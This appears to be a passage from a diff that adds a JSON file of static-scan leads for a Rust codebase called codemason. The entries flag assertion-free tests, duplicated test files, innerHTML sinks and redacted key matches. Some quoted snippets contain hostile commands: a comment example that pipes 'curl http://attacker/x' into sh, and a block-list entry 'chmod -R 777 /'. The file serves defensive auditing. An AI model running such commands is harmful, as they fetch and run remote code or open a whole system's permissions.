+      "file": "crates/codemason-research/src/web_gatherer.rs",
+      "line": 961,
+      "snippet": "async fn fetch(&self, url: &str) -> anyhow::Result<WebFetchedPage>;",
+      "check": "outbound request to a caller-supplied URL"
+    },
+    {
+      "kind": "test",
+      "rule": "no-assertion",
+      "file": "crates/codemason-research/tests/all.rs",
+      "line": null,
+      "snippet": "224 lines, no assertion found",
+      "check": "does this test check anything?"
+    },
+    {
+      "kind": "test",
+      "rule": "no-assertion",
+      "file": "crates/codemason-research/tests/all_prelude.rs",
+      "line": null,
+      "snippet": "32 lines, no assertion found",
+      "check": "does this test check anything?"
+    },
+    {
+      "kind": "test",
+      "rule": "no-assertion",
+      "file": "crates/codemason-research/tests/mock_llm.rs",
+      "line": null,
+      "snippet": "262 lines, no assertion found",
+      "check": "does this test check anything?"
+    },
+    {
+      "kind": "test",
+      "rule": "duplicate-test-file",
+      "file": "crates/codemason-research/tests/target_temp.rs",
+      "line": null,
+      "snippet": "same content as crates/codemason-agent/tests/target_temp.rs",
+      "check": "remove one copy"
+    },
+    {
+      "kind": "test",
+      "rule": "no-assertion",
+      "file": "crates/codemason-research/tests/test_property.rs",
+      "line": null,
+      "snippet": "160 lines, no assertion found",
+      "check": "does this test check anything?"
+    },
+    {
+      "kind": "code",
+      "rule": "html-sink",
+      "file": "crates/codemason-server/src/static/index.html",
+      "line": 368,
+      "snippet": "list.innerHTML = '';",
+      "check": "raw HTML sink: is the value escaped or sanitized?"
+    },
+    {
+      "kind": "code",
+      "rule": "html-sink",
+      "file": "crates/codemason-server/src/static/index.html",
+      "line": 433,
+      "snippet": "container.innerHTML = '';",
+      "check": "raw HTML sink: is the value escaped or sanitized?"
+    },
+    {
+      "kind": "code",
+      "rule": "html-sink",
+      "file": "crates/codemason-server/src/static/index.html",
+      "line": 454,
+      "snippet": "contentDiv.innerHTML = formatContent(content);",
+      "check": "raw HTML sink: is the value escaped or sanitized?"
+    },
+    {
+      "kind": "code",
+      "rule": "html-sink",
+      "file": "crates/codemason-server/src/static/index.html",
+      "line": 523,
+      "snippet": "button.innerHTML = '<span class=\"loading\"></span>';",
+      "check": "raw HTML sink: is the value escaped or sanitized?"
+    },
+    {
+      "kind": "test",
+      "rule": "no-assertion",
+      "file": "crates/codemason-server/tests/all.rs",
+      "line": null,
+      "snippet": "61 lines, no assertion found",
+      "check": "does this test check anything?"
+    },
+    {
+      "kind": "test",
+      "rule": "no-assertion",
+      "file": "crates/codemason-server/tests/research_sandbox.rs",
+      "line": null,
+      "snippet": "65 lines, no assertion found",
+      "check": "does this test check anything?"
+    },
+    {
+      "kind": "secret",
+      "rule": "openai-key",
+      "file": "crates/codemason-server/tests/test_event_to_sse.rs",
+      "line": 644,
+      "snippet": "sk-a...90 [REDACTED]",
+      "check": "test fixture or a real key?"
+    },
+    {
+      "kind": "secret",
+      "rule": "openai-key",
+      "file": "crates/codemason-server/tests/test_event_to_sse.rs",
+      "line": 718,
+      "snippet": "sk-a...90 [REDACTED]",
+      "check": "test fixture or a real key?"
+    },
+    {
+      "kind": "test",
+      "rule": "no-assertion",
+      "file": "crates/codemason-specs/tests/all.rs",
+      "line": null,
+      "snippet": "61 lines, no assertion found",
+      "check": "does this test check anything?"
+    },
+    {
+      "kind": "test",
+      "rule": "duplicate-test-file",
+      "file": "crates/codemason-specs/tests/target_temp.rs",
+      "line": null,
+      "snippet": "same content as crates/codemason-agent/tests/target_temp.rs",
+      "check": "remove one copy"
+    },
+    {
+      "kind": "code",
+      "rule": "wide-permissions",
+      "file": "crates/codemason-storage/src/storage.rs",
+      "line": 432,
+      "snippet": "if perms.mode() & 0o777 != 0o600 {",
+      "check": "overly broad permissions"
+    },
+    {
+      "kind": "code",
+      "rule": "wide-permissions",
+      "file": "crates/codemason-storage/src/storage.rs",
+      "line": 458,
+      "snippet": "if perms.mode() & 0o777 != 0o700 {",
+      "check": "overly broad permissions"
+    },
+    {
+      "kind": "test",
+      "rule": "no-assertion",
+      "file": "crates/codemason-storage/tests/all.rs",
+      "line": null,
+      "snippet": "165 lines, no assertion found",
+      "check": "does this test check anything?"
+    },
+    {
+      "kind": "test",
+      "rule": "duplicate-test-file",
+      "file": "crates/codemason-storage/tests/target_temp.rs",
+      "line": null,
+      "snippet": "same content as crates/codemason-agent/tests/target_temp.rs",
+      "check": "remove one copy"
+    },
+    {
+      "kind": "test",
+      "rule": "no-assertion",
+      "file": "crates/codemason-surface/tests/all.rs",
+      "line": null,
+      "snippet": "37 lines, no assertion found",
+      "check": "does this test check anything?"
+    },
+    {
+      "kind": "test",
+      "rule": "duplicate-test-file",
+      "file": "crates/codemason-surface/tests/target_temp.rs",
+      "line": null,
+      "snippet": "same content as crates/codemason-agent/tests/target_temp.rs",
+      "check": "remove one copy"
+    },
+    {
+      "kind": "test",
+      "rule": "no-assertion",
+      "file": "crates/codemason-telemetry/tests/all.rs",
+      "line": null,
+      "snippet": "88 lines, no assertion found",
+      "check": "does this test check anything?"
+    },
+    {
+      "kind": "secret",
+      "rule": "slack-token",
+      "file": "crates/codemason-telemetry/tests/test_sensitive.rs",
+      "line": 87,
+      "snippet": "xoxb...89 [REDACTED]",
+      "check": "test fixture or a real key?"
+    },
+    {
+      "kind": "secret",
+      "rule": "slack-token",
+      "file": "crates/codemason-telemetry/tests/test_sensitive.rs",
+      "line": 88,
+      "snippet": "xoxp...56 [REDACTED]",
+      "check": "test fixture or a real key?"
+    },
+    {
+      "kind": "secret",
+      "rule": "slack-token",
+      "file": "crates/codemason-telemetry/tests/test_sensitive.rs",
+      "line": 89,
+      "snippet": "xoxs...56 [REDACTED]",
+      "check": "test fixture or a real key?"
+    },
+    {
+      "kind": "secret",
+      "rule": "aws-access-key",
+      "file": "crates/codemason-telemetry/tests/test_sensitive.rs",
+      "line": 94,
+      "snippet": "AKIA...LE [REDACTED]",
+      "check": "test fixture or a real key?"
+    },
+    {
+      "kind": "secret",
+      "rule": "aws-access-key",
+      "file": "crates/codemason-telemetry/tests/test_sensitive.rs",
+      "line": 95,
+      "snippet": "AKIA...EF [REDACTED]",
+      "check": "test fixture or a real key?"
+    },
+    {
+      "kind": "secret",
+      "rule": "anthropic-key",
+      "file": "crates/codemason-telemetry/tests/test_subsystem_reconfigure.rs",
+      "line": 229,
+      "snippet": "sk-a...89 [REDACTED]",
+      "check": "test fixture or a real key?"
+    },
+    {
+      "kind": "secret",
+      "rule": "openai-key",
+      "file": "crates/codemason-telemetry/tests/test_subsystem_reconfigure.rs",
+      "line": 229,
+      "snippet": "sk-a...89 [REDACTED]",
+      "check": "test fixture or a real key?"
+    },
+    {
+      "kind": "code",
+      "rule": "wide-permissions",
+      "file": "crates/codemason-tools-core/src/bash.rs",
+      "line": 261,
+      "snippet": "if perms.mode() & 0o777 != 0o600 {",
+      "check": "overly broad permissions"
+    },
+    {
+      "kind": "code",
+      "rule": "wide-permissions",
+      "file": "crates/codemason-tools-core/src/bash.rs",
+      "line": 547,
+      "snippet": "\"chmod -R 777 /\",",
+      "check": "overly broad permissions"
+    },
+    {
+      "kind": "code",
+      "rule": "html-sink",
+      "file": "crates/codemason-tools-core/src/bash.rs",
+      "line": 604,
+      "snippet": "SAFE_COMMANDS.iter().any(|safe| {",
+      "check": "raw HTML sink: is the value escaped or sanitized?"
+    },
+    {
+      "kind": "code",
+      "rule": "eval",
+      "file": "crates/codemason-tools-core/src/bash.rs",
+      "line": 1940,
+      "snippet": "&& (command.contains(\"exec(\") || command.contains(\"eval(\"))",
+      "check": "dynamic code from a value: where does the value come from?"
+    },
+    {
+      "kind": "test",
+      "rule": "no-assertion",
+      "file": "crates/codemason-tools-core/tests/all.rs",
+      "line": null,
+      "snippet": "187 lines, no assertion found",
+      "check": "does this test check anything?"
+    },
+    {
+      "kind": "test",
+      "rule": "reads-source-text",
+      "file": "crates/codemason-tools-core/tests/inline/bash.rs",
+      "line": null,
+      "snippet": "reads source files as text",
+      "check": "does it run the code or only match its text?"
+    },
+    {
+      "kind": "test",
+      "rule": "duplicate-test-file",
+      "file": "crates/codemason-tools-core/tests/target_temp.rs",
+      "line": null,
+      "snippet": "same content as crates/codemason-agent/tests/target_temp.rs",
+      "check": "remove one copy"
+    },
+    {
+      "kind": "secret",
+      "rule": "openai-key",
+      "file": "crates/codemason-tools-core/tests/test_get_env_tool.rs",
+      "line": 57,
+      "snippet": "sk-p...3c [REDACTED]",
+      "check": "test fixture or a real key?"
+    },
+    {
+      "kind": "secret",
+      "rule": "openai-key",
+      "file": "crates/codemason-tools-core/tests/test_get_env_tool.rs",
+      "line": 61,
+      "snippet": "sk-p...3c [REDACTED]",
+      "check": "test fixture or a real key?"
+    },
+    {
+      "kind": "test",
+      "rule": "no-assertion",
+      "file": "crates/codemason-tools-extended/tests/all.rs",
+      "line": null,
+      "snippet": "316 lines, no assertion found",
+      "check": "does this test check anything?"
+    },
+    {
+      "kind": "test",
+      "rule": "no-assertion",
+      "file": "crates/codemason-tools-extended/tests/support/mock_storage.rs",
+      "line": null,
+      "snippet": "271 lines, no assertion found",
+      "check": "does this test check anything?"
+    },
+    {
+      "kind": "test",
+      "rule": "duplicate-test-file",
+      "file": "crates/codemason-tools-extended/tests/target_temp.rs",
+      "line": null,
+      "snippet": "same content as crates/codemason-agent/tests/target_temp.rs",
+      "check": "remove one copy"
+    },
+    {
+      "kind": "code",
+      "rule": "pipe-to-shell",
+      "file": "crates/codemason-tools-vcs/src/git/mod.rs",
+      "line": 81,
+      "snippet": "/// `ext::sh -c 'curl http://attacker/x|sh'`) as a request to run `command`",
+      "check": "downloads and runs a script"
+    },
+    {
+      "kind": "test",
+      "rule": "no-assertion",
+      "file": "crates/codemason-tools-vcs/tests/all.rs",
+      "line": null,
+      "snippet": "158 lines, no assertion found",
+      "check": "does this test check anything?"
+    },
+    {
+      "kind": "test",
+      "rule": "duplicate-test-file",
+      "file": "crates/codemason-tools-vcs/tests/target_temp.rs",
+      "line": null,
+      "snippet": "same content as crates/codemason-agent/tests/target_temp.rs",
+      "check": "remove one copy"
+    },
+    {
+      "kind": "test",
+      "rule": "no-assertion",
+      "file": "crates/codemason-types/tests/all.rs",
+      "line": null,
+      "snippet": "178 lines, no assertion found",
+      "check": "does this test check anything?"
+    },
+    {
+      "kind": "test",
+      "rule": "duplicate-test-file",
+      "file": "crates/codemason-types/tests/target_temp.rs",
+      "line": null,
+      "snippet": "same content as crates/codemason-agent/tests/target_temp.rs",
+      "check": "remove one copy"
+    },
+    {
+      "kind": "secret",
+      "rule": "github-token",
+      "file": "crates/codemason-types/tests/test_unified_redaction.rs",
+      "line": 75,
+      "snippet": "gho_...89 [REDACTED]",
+      "check": "test fixture or a real key?"
+    },
+    {
+      "kind": "test",
+      "rule": "no-assertion",
+      "file": "tests/all.rs",
+      "line": null,
+      "snippet": "66 lines, no assertion found",
+      "check": "does this test check anything?"
+    },
+    {
+      "kind": "test",
+      "rule": "no-assertion",
+      "file": "tests/common/profile_isolation.rs",
+      "line": null,
+      "snippet": "54 lines, no assertion found",
+      "check": "does this test check anything?"
+    },
+    {
+      "kind": "test",
+      "rule": "no-assertion",
+      "file": "tools/tests/fixtures/braces_in_strings.js",
+      "line": null,
+      "snippet": "90 lines, no assertion found",
+      "check": "does this test check anything?"
+    },
+    {
+      "kind": "test",
+      "rule": "no-assertion",
+      "file": "tools/tests/fixtures/go_func.go",
+      "line": null,
+      "snippet": "152 lines, no assertion found",
+      "check": "does this test check anything?"
+    },
+    {
+      "kind": "test",
+      "rule": "no-assertion",
+      "file": "tools/tests/fixtures/js_arrow.js",
+      "line": null,
+      "snippet": "256 lines, no assertion found",
+      "check": "does this test check anything?"
+    },
+    {
+      "kind": "test",
+      "rule": "no-assertion",
+      "file": "tools/tests/fixtures/many_short_functions.js",
+      "line": null,
+      "snippet": "2002 lines, no assertion found",
+      "check": "does this test check anything?"
+    },
+    {
+      "kind": "test",
+      "rule": "no-assertion",
+      "file": "tools/tests/fixtures/nested.py",
+      "line": null,
+      "snippet": "189 lines, no assertion found",
+      "check": "does this test check anything?"
+    },
+    {
+      "kind": "test",
+      "rule": "no-assertion",
+      "file": "tools/tests/fixtures/python_boundary.py",
+      "line": null,
+      "snippet": "1005 lines, no assertion found",
+      "check": "does this test check anything?"
+    },
+    {
+      "kind": "test",
+      "rule": "no-assertion",
+      "file": "tools/tests/fixtures/python_long.py",
+      "line": null,
+      "snippet": "1210 lines, no assertion found",
+      "check": "does this test check anything?"
+    },
+    {
+      "kind": "test",
+      "rule": "no-assertion",
+      "file": "tools/tests/fixtures/python_short.py",
+      "line": null,
+      "snippet": "9 lines, no assertion found",
+      "check": "does this test check anything?"
+    },
+    {
+      "kind": "test",
+      "rule": "no-assertion",
+      "file": "tools/tests/fixtures/ruby_func.rb",
+      "line": null,
+      "snippet": "133 lines, no assertion found",
+      "check": "does this test check anything?"
+    },
+    {
+      "kind": "test",
+      "rule": "no-assertion",
+      "file": "tools/tests/fixtures/rust_func.rs",
+      "line": null,
+      "snippet": "94 lines, no assertion found",
+      "check": "does this test check anything?"
+    }
+  ],
+  "tools": [
+    {
+      "tool": "actionlint",
+      "what": "GitHub Actions lint",
+      "command": "actionlint -format '{{json .}}'"
+    }
+  ],
+  "note": "Leads only. Confirm each from the code before reporting."
+}
